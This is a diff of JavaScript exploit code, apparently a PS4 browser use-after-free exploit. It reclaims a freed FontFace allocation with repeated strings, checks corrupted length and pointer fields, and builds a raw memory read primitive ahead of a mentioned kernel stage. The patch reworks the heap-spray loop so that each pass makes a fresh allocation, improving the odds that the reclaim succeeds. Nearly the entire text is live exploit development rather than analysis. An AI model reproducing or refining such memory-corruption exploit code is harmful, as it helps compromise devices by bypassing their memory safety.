@@ -336,11 +336,13 @@ function run(){
     pool=[];
     plog("X1408S-FREED","h0="+hx(u8,0,24));
     function checkB(){ var len=dv.getUint32(4,true), ptr=dv.getBigUint64(8,true); return (len>=800 && len<=900 && ptr===B+20n && u8[20]===0x42); }
-    /* port fix (speed): the owner string is the same every iteration --
-       hoist "B".repeat(L) out of the loop instead of rebuilding an 850-char
-       string up to 128 times. Identical result, one allocation. */
-    var owner=null, ownerName="", ownerLen=0, sRepeat="B".repeat(L);
+    /* Each pass needs a fresh candidate allocation: repeating the same
+       check against one already-created string did not give the allocator
+       another chance to reuse the freed FontFace backing. Keep the original
+       bounded 128-pass cap to avoid unbounded churn. */
+    var owner=null, ownerName="", ownerLen=0;
     for(var rep=0; rep<128 && !owner; rep++){
+      var sRepeat="B".repeat(L);
       if(checkB()){ owner=sRepeat; ownerName="REPEAT"; ownerLen=dv.getUint32(4,true); break; }
     }
     if(!owner){
@@ -353,7 +355,7 @@ function run(){
          kernel stage writes anything. One clean reload is the conservative
          recovery: it can refresh the heap without repeatedly pressuring the
          PS4 browser's limited memory. */
-      var earlyRetry=false, earlyTry=0, earlyMax=1, earlyKey="x1408s_early_try_rev31";
+      var earlyRetry=false, earlyTry=0, earlyMax=1, earlyKey="x1408s_early_try_rev33";
       try{
         earlyTry=parseInt(sessionStorage.getItem(earlyKey)||"0",10)||0;
         if(earlyTry<earlyMax){
@@ -370,7 +372,7 @@ function run(){
       plog("X1408S-NOWIN","early FontFace reclaim missed after "+earlyMax+" clean retries");
       return;
     }
-    try{ sessionStorage.removeItem("x1408s_early_try_rev31"); }catch(e){}
+    try{ sessionStorage.removeItem("x1408s_early_try_rev33"); }catch(e){}
     plog("X1408S-STR","name="+ownerName+" len="+ownerLen+" h="+hx(u8,0,40));
     function rawRead(addr, n){
       dv.setUint32(4, n+8, true);
